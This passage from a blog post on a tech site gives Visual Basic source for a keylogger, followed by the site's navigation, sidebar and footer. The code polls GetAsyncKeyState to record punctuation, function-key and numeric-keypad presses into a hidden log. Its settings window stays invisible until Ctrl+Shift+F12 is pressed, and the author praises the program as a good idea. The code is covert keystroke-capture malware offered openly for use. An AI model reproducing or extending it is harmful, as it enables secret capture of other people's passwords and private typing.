+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;|&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the ] key and the } key<br>
+lngKeyState = GetAsyncKeyState(&amp;HDD)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;]&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the &rsquo; key and the &quot; key<br>
+lngKeyState = GetAsyncKeyState(&amp;HDE)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;&rsquo;&rdquo;<br>
+End If<br>
+If lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + Chr$(34)<br>
+End If</p>
+<p>&lsquo;Record * key<br>
+lngKeyState = GetAsyncKeyState(vbKeyMultiply)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;*&rdquo;<br>
+End If</p>
+<p>&lsquo;Record / key<br>
+lngKeyState = GetAsyncKeyState(vbKeyDivide)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;/&rdquo;<br>
+End If</p>
+<p>&lsquo;Record + key<br>
+lngKeyState = GetAsyncKeyState(vbKeyAdd)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;+&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the - key<br>
+lngKeyState = GetAsyncKeyState(vbKeySubtract)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;-&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the Del key<br>
+lngKeyState = GetAsyncKeyState(vbKeyDecimal)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{Del}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the F1 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF1)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F1}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F2 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF2)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F2}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F3 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF3)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F3}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F4 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF4)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F4}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F5 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF5)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F5}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F6 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF6)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F6}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F7 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF7)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F7}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F8 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF8)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F8}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F9 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF9)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F9}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F10 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF10)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F10}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F11 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF11)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F11}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record F12 key<br>
+lngKeyState = GetAsyncKeyState(vbKeyF12)<br>
+If lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{F12}&rdquo;<br>
+End If</p>
+<p>&lsquo;Display the system settings screen when Ctrl + Shift + F12 is pressed<br>
+If lngShift &lt;&gt; 0 And GetAsyncKeyState(vbKeyControl) And (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+frmMain.Visible = True<br>
+End If</p>
+<p>&lsquo;Record NumLock key<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumlock)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{NumLock}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record ScrollLock key<br>
+lngKeyState = GetAsyncKeyState(vbKeyScrollLock)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{ScrollLock}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record PrintScreen key<br>
+lngKeyState = GetAsyncKeyState(vbKeyPrint)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{PrintScreen}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the PageUp key<br>
+lngKeyState = GetAsyncKeyState(vbKeyPageUp)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{PageUp}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the PageDown key<br>
+lngKeyState = GetAsyncKeyState(vbKeyPageDown)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;{PageDown}&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the 1 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad1)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;1&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the 2 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad2)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;2&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the 3 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad3)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;3&rdquo;<br>
+End If</p>
+<p>&lsquo;Record the 4 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad4)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;4&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 5 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad5)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;5&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 6 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad6)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;6&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 7 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad7)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;7&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 8 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad8)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;8&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 9 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad9)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;9&rdquo;<br>
+End If</p>
+<p>&rsquo; Record the 0 on the numeric keypad<br>
+lngKeyState = GetAsyncKeyState(vbKeyNumpad0)<br>
+If (lngKeyState And &amp;H1) = &amp;H1 Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;0&rdquo;<br>
+End If</p>
+<p>End Sub</p>
+<p>This program isn&rsquo;t very difficult; it&rsquo;s just a good idea. I hope everyone can come up with some good ideas too.</p>
+<p>blood (original author)</p>
+
+  </div>
+
+  
+<div class="post-tags">
+  <span class="post-tags-label">Filed under</span>
+  <a class="tag" href="../../info/tag/Script.html" rel="tag">Script</a>
+</div>
+
+</article>
+
+<nav class="post-nav" aria-label="More posts">
+  <a class="post-nav-link" href="../../info/archives/38.html"><span>← Newer</span>Write a program in VB to shut down the computer at a scheduled time.</a>
+  <a class="post-nav-link post-nav-right" href="../../info/archives/40.html"><span>Older →</span>What exactly has VB done for us?</a>
+</nav>
+<section class="card related-posts">
+  <h2 class="card-title">Keep reading</h2>
+  <ul class="link-list">
+    <li><a href="../../info/archives/368.html">21 Practical PHP Code Snippets</a><span>→</span></li>
+    <li><a href="../../info/archives/260.html">Top 10 Essentials for Mastering PHP</a><span>→</span></li>
+    <li><a href="../../info/archives/258.html">VB Solves the Problem of Unicode Text Conversion</a><span>→</span></li>
+    <li><a href="../../info/archives/64.html">A Web-based ASP QQ Program</a><span>→</span></li>
+    <li><a href="../../info/archives/63.html">ASP applet using xmlhttp to check whether a domain name is registered</a><span>→</span></li>
+    <li><a href="../../info/archives/53.html">Implementing Private Key Encryption of Chinese and English Text with VB6</a><span>→</span></li>
+    <li><a href="../../info/archives/45.html">A Collection of Practical VB Mini Programs</a><span>→</span></li>
+    <li><a href="../../info/archives/44.html">Writing an Asynchronous Multithreaded Download Program in VB</a><span>→</span></li>
+    <li><a href="../../info/archives/43.html">Complete VB source code for a templated screensaver program</a><span>→</span></li>
+    <li><a href="../../info/archives/42.html">Implementing automatic form hiding in VB</a><span>→</span></li>
+    <li><a href="../../info/archives/41.html">Writing Network Monitoring Software with VB</a><span>→</span></li>
+    <li><a href="../../info/archives/40.html">What exactly has VB done for us?</a><span>→</span></li>
+  </ul>
+</section>
+
+    </main>
+    <aside class="sidebar" aria-label="Sidebar">
+  <section class="card" id="site-search">
+    <h2 class="card-title">Search</h2>
+    <form class="search-form" method="get" action="https://www.google.com/search" role="search">
+      <label class="sr-only" for="sidebar-search">Search Web &amp; Business</label>
+      <input id="sidebar-search" type="search" name="q" placeholder="Search this section…" autocomplete="off">
+      <button type="submit" aria-label="Submit search">
+        <svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M16.5 16.5 21 21"/></svg>
+      </button>
+    </form>
+  </section>
+
+  <section class="card">
+    <h2 class="card-title">Categories</h2>
+    <ul class="link-list">
+      <li><a href="../../info/cat/review.html">review</a><span>230</span></li>
+      <li><a href="../../info/cat/news.html">news</a><span>91</span></li>
+      <li><a href="../../info/cat/plan.html">plan</a><span>84</span></li>
+      <li><a href="../../info/cat/seo.html">seo</a><span>80</span></li>
+      <li><a href="../../info/cat/service.html">service</a><span>73</span></li>
+      <li><a href="../../info/cat/program.html">program</a><span>68</span></li>
+      <li><a href="../../info/cat/application.html">application</a><span>63</span></li>
+      <li><a href="../../info/cat/design.html">design</a><span>30</span></li>
+      <li><a href="../../info/cat/server.html">server</a><span>22</span></li>
+      <li><a href="../../info/cat/reviews.html">Reviews</a><span>0</span></li>
+      <li><a href="../../info/cat/planning.html">Planning</a><span>0</span></li>
+      <li><a href="../../info/cat/operations.html">Operations</a><span>0</span></li>
+      <li><a href="../../info/cat/hosting.html">Hosting</a><span>0</span></li>
+    </ul>
+  </section>
+
+  <section class="card">
+    <h2 class="card-title">Popular tags</h2>
+    <div class="tag-cloud">
+      <a class="tag" href="../../info/tag/Seo.html">Seo</a>
+      <a class="tag" href="../../info/tag/Tech.html">Tech</a>
+      <a class="tag" href="../../info/tag/WebPlan.html">WebPlan</a>
+      <a class="tag" href="../../info/tag/Internet.html">Internet</a>
+      <a class="tag" href="../../info/tag/Programming.html">Programming</a>
+      <a class="tag" href="../../info/tag/Script.html">Script</a>
+      <a class="tag" href="../../info/tag/WebDesign.html">WebDesign</a>
+      <a class="tag" href="../../info/tag/Google.html">Google</a>
+      <a class="tag" href="../../info/tag/Baidu.html">Baidu</a>
+      <a class="tag" href="../../info/tag/Webmaster.html">Webmaster</a>
+      <a class="tag" href="../../info/tag/QQ.html">QQ</a>
+      <a class="tag" href="../../info/tag/Blog.html">Blog</a>
+      <a class="tag" href="../../info/tag/Resource.html">Resource</a>
+      <a class="tag" href="../../info/tag/Microblog.html">Microblog</a>
+      <a class="tag" href="../../info/tag/Ecommerce.html">Ecommerce</a>
+      <a class="tag" href="../../info/tag/Microsoft.html">Microsoft</a>
+      <a class="tag" href="../../info/tag/Website.html">Website</a>
+      <a class="tag" href="../../info/tag/Mobile.html">Mobile</a>
+      <a class="tag" href="../../info/tag/Software.html">Software</a>
+      <a class="tag" href="../../info/tag/IE.html">IE</a>
+      <a class="tag" href="../../info/tag/Facebook.html">Facebook</a>
+      <a class="tag" href="../../info/tag/GoogleEarth.html">GoogleEarth</a>
+      <a class="tag" href="../../info/tag/News.html">News</a>
+      <a class="tag" href="../../info/tag/Windows.html">Windows</a>
+      <a class="tag" href="../../info/tag/BlogTips.html">BlogTips</a>
+      <a class="tag" href="../../info/tag/Twitter.html">Twitter</a>
+      <a class="tag" href="../../info/tag/AdSense.html">AdSense</a>
+      <a class="tag" href="../../info/tag/Apple.html">Apple</a>
+      <a class="tag" href="../../info/tag/Sns.html">Sns</a>
+      <a class="tag" href="../../info/tag/Chrome.html">Chrome</a>
+      <a class="tag" href="../../info/tag/Firefox.html">Firefox</a>
+      <a class="tag" href="../../info/tag/WordPress.html">WordPress</a>
+      <a class="tag" href="../../info/tag/GoogleMaps.html">GoogleMaps</a>
+      <a class="tag" href="../../info/tag/GooglePlus.html">GooglePlus</a>
+      <a class="tag" href="../../info/tag/Money.html">Money</a>
+    </div>
+  </section>
+
+  <section class="card">
+    <h2 class="card-title">More from Moonlight</h2>
+    <ul class="link-list">
+      <li><a href="../../weibo/">Moonlight Notes</a><span>→</span></li>
+      <li><a href="../../google/">Maps &amp; Earth</a><span>→</span></li>
+      <li><a href="../../movie/">Film Reviews</a><span>→</span></li>
+      <li><a href="../../info/">Web &amp; Business</a><span>→</span></li>
+      <li><a href="../../apps/">App Watch</a><span>→</span></li>
+    </ul>
+  </section>
+
+</aside>
+
+  </div>
+  <footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-grid">
+      <div class="footer-about">
+        <a class="brand footer-brand" href="../../index.html">
+          <span class="brand-mark" aria-hidden="true">◐</span>
+          <span class="brand-text">Moonlight Blog</span>
+        </a>
+        <p>Moonlight Blog — clear, practical writing on technology, search, the web, maps, film, and the apps we use every day.</p>
+        <a class="footer-rss" href="../../rss.xml">RSS feed →</a>
+      </div>
+
+      <div>
+        <h3>Explore</h3>
+        <ul class="footer-links"><li><a href="../../index.html">Moonlight Blog</a></li><li><a href="../../weibo/">Moonlight Notes</a></li><li><a href="../../google/">Maps &amp; Earth</a></li><li><a href="../../movie/">Film Reviews</a></li><li><a href="../../info/">Web &amp; Business</a></li><li><a href="../../apps/">App Watch</a></li>
+        </ul>
+      </div>
+
+      <div>
+        <h3>Browse</h3>
+        <ul class="footer-links"><li><a href="../../index.html">Home</a></li><li><a href="../../cat/tech.html">Tech</a></li><li><a href="../../cat/internet.html">Internet</a></li><li><a href="../../cat/software.html">Software</a></li><li><a href="../../cat/webmaster.html">Webmaster</a></li><li><a href="../../cat/seo.html">SEO</a></li><li><a href="../../cat/weblog.html">Weblog</a></li><li><a href="../../cat/map.html">Maps</a></li><li><a href="../../google/">Earth</a></li><li><a href="../../weibo/">Notes</a></li><li><a href="../../movie/">Film</a></li>
+        </ul>
+      </div>
+
+      <div>
+        <h3>Elsewhere</h3>
+        <ul class="footer-links">
+          <li><a href="../../about/">About this site</a></li>
+          <li><a href="mailto:hello@moonlight.example">Email the author</a></li>
+          <li><a href="../../rss.xml">Subscribe by RSS</a></li>
+          <li><a href="../../privacy/">Privacy</a></li>
+        </ul>
+      </div>
+    </div>
+    <div class="footer-bottom">
+      <span>© 2026 Moonlight Blog. All rights reserved.</span>
+      <span>Built with Hugo. Written in plain text.</span>
+    </div>
+  </div>
+</footer>
+
+  <script src="../../theme/app.js" defer></script>
+</body>
+</html>
